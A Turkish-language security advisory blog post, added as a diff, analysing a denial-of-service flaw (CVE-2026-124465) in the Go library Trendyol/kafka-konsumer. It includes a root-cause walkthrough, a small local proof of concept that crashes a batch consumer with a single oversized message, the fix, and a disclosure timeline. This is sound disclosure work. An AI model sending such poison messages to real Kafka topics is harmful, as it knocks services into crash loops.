@@ -1,0 +1,165 @@
+---
+title: "Trendyol kafka-konsumer: Batch Consumer Panic DoS (CVE-2026-124465)"
+summary: "Trendyol/kafka-konsumer (>= 2.3.3, < 2.6.18) kütüphanesinde tek bir büyük Kafka mesajının batch consumer'ı panic ile çökertip sonsuz yeniden başlatma döngüsüne sokan CVE-2026-124465 zafiyetinin teknik analizi ve v2.6.18 yaması."
+publishedAt: "2026-11-08"
+tag: "Siber Güvenlik"
+image: "/images/trendyol.jpg"
+keywords:
+  - "CVE-2026-124465"
+  - "cve-2026-124465"
+  - "trendyol cve"
+  - "trendyol zafiyet"
+  - "trendyol kafka-konsumer"
+  - "kafka-konsumer dos"
+  - "GHSA-jjgw-p88q-qrxr"
+  - "GHSA-5hcw-679g-g6cq"
+  - "CWE-617"
+  - "efe kirbas trendyol"
+  - "efe k"
+---
+
+## Genel Bakış
+
+Trendyol'un açık kaynaklı Go Kafka tüketici kütüphanesi [`Trendyol/kafka-konsumer`](https://github.com/Trendyol/kafka-konsumer) üzerinde yaptığım kaynak kod incelemesinde, **2.3.3 ile 2.6.17** arası sürümleri etkileyen bir hizmet reddi (DoS) zafiyeti tespit ettim (`CVE-2026-124465` / `GHSA-jjgw-p88q-qrxr`).
+
+`BatchConfiguration.MessageGroupByteSizeLimit` ayarı etkinken belirlenen bayt sınırından daha büyük tek bir Kafka kaydı geldiğinde, `batch_consumer.go` içindeki `chunkMessagesOptimized` fonksiyonu uygulama callback'i çalışmadan ve offset commit edilmeden önce `panic(...)` çağırıyordu. İlgili Kafka topic'ine yazma yetkisi olan herhangi bir üretici, tek bir "poison" mesajla consumer sürecini kalıcı bir çökme döngüsüne (crash loop) sokabiliyordu.
+
+| Özellik | Ayrıntılar |
+|---|---|
+| **CVE Kimliği** | [CVE-2026-124465](https://www.cve.org/CVERecord?id=CVE-2026-124465) |
+| **GHSA Kimliği** | [GHSA-jjgw-p88q-qrxr](https://github.com/Trendyol/kafka-konsumer/security/advisories/GHSA-jjgw-p88q-qrxr) / [GHSA-5hcw-679g-g6cq](https://github.com/advisories/GHSA-5hcw-679g-g6cq) |
+| **Hedef Paket** | `github.com/Trendyol/kafka-konsumer` (Go) |
+| **Etkilenen Sürümler** | `>= 2.3.3, < 2.6.18` |
+| **Yamalı Sürüm** | `v2.6.18` |
+| **Zafiyet Sınıfı** | CWE-617 (Reachable Assertion) |
+| **Önem Derecesi** | Yüksek (CVSS 4.0: 7.1) / Orta (CVSS 3.1: 6.5) |
+| **Araştırmacı** | Efe KIRBAŞ |
+| **Durum** | `v2.6.18` ile yamalandı |
+
+---
+
+## Kök Neden Analizi
+
+[`batch_consumer.go`](https://github.com/Trendyol/kafka-konsumer/blob/v2.6.17/batch_consumer.go#L204-L264) (v2.6.17) içinde `batchConsumer.consume` (245–264. satırlar), gelen mesajları batch halinde boşaltırken `BatchConsumeFn` çağrılmadan ve Kafka offset'leri commit edilmeden önce `chunkMessagesOptimized` (204–225. satırlar) fonksiyonunu çağırıyor.
+
+`chunkByteSize` (`MessageGroupByteSizeLimit`) sıfırdan büyük ayarlandığında, `chunkMessagesOptimized` sıradaki mesajın mevcut chunk'ın bayt limitini aşıp aşmadığını denetliyor. Eğer `currentChunk` boşsa (yani tek başına o mesaj `MessageGroupByteSizeLimit` sınırından büyükse) hata dönmek veya mesajı tek başına işlemek yerine doğrudan `panic(...)` fırlatıyordu:
+
+```go
+// batch_consumer.go (v2.6.17)
+if len(currentChunk) >= chunkSize || (chunkByteSize > 0 && currentChunkBytes+messageByteSize > chunkByteSize) {
+    if len(currentChunk) == 0 {
+        panic(fmt.Sprintf("invalid chunk byte size (messageGroupByteSizeLimit) %d, "+
+            "message byte size is %d, bigger!, increase chunk byte size limit", chunkByteSize, messageByteSize))
+    }
+    chunks = append(chunks, currentChunk)
+    currentChunk = make([]*Message, 0, chunkSize)
+    currentChunkBytes = 0
+}
+```
+
+Bu `panic` tüketici döngüsünde yakalanmadığı için:
+1. Go süreci `BatchConsumeFn` hiç çalışmadan sonlanıyor.
+2. Büyük boyutlu kaydın Kafka offset'i commit edilmiyor.
+3. Kubernetes, systemd veya başka bir süreç yöneticisi uygulamayı yeniden başlattığında consumer aynı commit edilmemiş offset'i tekrar okuyup yeniden çöküyor.
+
+Sorun, pozitif `MessageGroupByteSizeLimit` tanımlı batch consumer'larda, boyutu bu sınırı aşan ancak Kafka broker ve reader `MaxBytes` sınırları içinde kalan her mesajla tetiklenebiliyor.
+
+---
+
+## PoC (Doğrulama Adımları)
+
+Yerel bir Kafka broker (`localhost:9092`) üzerinde `input` adında bir topic oluşturup `MessageGroupByteSizeLimit: 1024` ile batch consumer başlatın:
+
+```go
+consumer, err := konsumer.NewConsumer(&konsumer.ConsumerConfig{
+    Reader: konsumer.ReaderConfig{
+        Brokers:  []string{"localhost:9092"},
+        Topic:    "input",
+        GroupID:  "crash-repro",
+        MaxBytes: 2 << 20,
+    },
+    Concurrency: 1,
+    BatchConfiguration: &konsumer.BatchConfiguration{
+        MessageGroupLimit:         1,
+        MessageGroupByteSizeLimit: 1024,
+        BatchConsumeFn: func([]*konsumer.Message) error {
+            return nil
+        },
+    },
+})
+if err != nil {
+    log.Fatal(err)
+}
+consumer.Consume()
+select {}
+```
+
+`github.com/segmentio/kafka-go` ile değeri 1.025 bayt olan tek bir kayıt gönderin:
+
+```go
+writer := &kafkaio.Writer{
+    Addr:  kafkaio.TCP("localhost:9092"),
+    Topic: "input",
+}
+defer writer.Close()
+
+err := writer.WriteMessages(
+    context.Background(),
+    kafkaio.Message{Value: bytes.Repeat([]byte("A"), 1025)},
+)
+if err != nil {
+    log.Fatal(err)
+}
+```
+
+**Gözlenen sonuç:** Consumer süreci `invalid chunk byte size` içeren bir panic ile anında kapanır. `BatchConsumeFn` hiç çağrılmaz ve süreç her yeniden başladığında aynı offset'i tekrar okuyarak yeniden çöker.
+
+---
+
+## Etki
+
+- **Erişilebilirlik (DoS):** Tüketilen Kafka topic'ine yazma yetkisi olan bir üretici veya saldırgan, tek bir büyük kayıtla batch consumer servisini sürekli çökme döngüsünde tutabilir.
+- **Gizlilik / Bütünlük:** Veri sızıntısı veya veri bozulması söz konusu değildir; etki yalnızca servisin erişilebilirliği üzerindedir.
+
+---
+
+## v2.6.18 Yaması
+
+Trendyol zafiyeti [`a290c08`](https://github.com/Trendyol/kafka-konsumer/commit/a290c08b81c70c2d5d4e1f40e4997eae34306078) commit'iyle düzeltip [`v2.6.18`](https://github.com/Trendyol/kafka-konsumer/releases/tag/v2.6.18) sürümünü yayınladı.
+
+Yama ile `len(currentChunk) == 0` durumundaki `panic()` kaldırıldı; bölünemeyen tek bir büyük mesaj artık kendi başına tek mesajlık bir batch içine alınıp normal şekilde işleniyor:
+
+```go
+// batch_consumer.go (v2.6.18)
+if len(currentChunk) >= chunkSize || (chunkByteSize > 0 && currentChunkBytes+messageByteSize > chunkByteSize) {
+    if len(currentChunk) > 0 {
+        chunks = append(chunks, currentChunk)
+        currentChunk = make([]*Message, 0, chunkSize)
+        currentChunkBytes = 0
+    }
+}
+```
+
+`github.com/Trendyol/kafka-konsumer` paketinin `2.3.3`–`2.6.17` sürümlerini kullanan projelerin `v2.6.18` veya üstüne yükseltmesi gerekir.
+
+---
+
+## Bildirim Zaman Çizelgesi
+
+| Tarih | Olay |
+|---|---|
+| 16 Ekim 2026 | Zafiyet GitHub Security Advisories (`GHSA-jjgw-p88q-qrxr`) üzerinden özel olarak bildirildi |
+| 18 Ekim 2026 | Bildirim maintainer (`@Abdulsametileri`) tarafından onaylandı; yama (`a290c08`) commit edildi |
+| 21 Ekim 2026 | `GHSA-jjgw-p88q-qrxr` yayınlandı ve `v2.6.18` sürümü çıktı |
+| 8 Kasım 2026 | `CVE-2026-124465` ve Global Advisory (`GHSA-5hcw-679g-g6cq`) yayınlandı |
+
+---
+
+## Kaynaklar
+
+- [cve.org: CVE-2026-124465](https://www.cve.org/CVERecord?id=CVE-2026-124465)
+- [NVD Kaydı: CVE-2026-124465](https://nvd.nist.gov/vuln/detail/CVE-2026-124465)
+- [Trendyol Security Advisory (GHSA-jjgw-p88q-qrxr)](https://github.com/Trendyol/kafka-konsumer/security/advisories/GHSA-jjgw-p88q-qrxr)
+- [GitHub Advisory Database (GHSA-5hcw-679g-g6cq)](https://github.com/advisories/GHSA-5hcw-679g-g6cq)
+- [Yama Commit'i (a290c08)](https://github.com/Trendyol/kafka-konsumer/commit/a290c08b81c70c2d5d4e1f40e4997eae34306078)
+- [Sürüm v2.6.18](https://github.com/Trendyol/kafka-konsumer/releases/tag/v2.6.18)
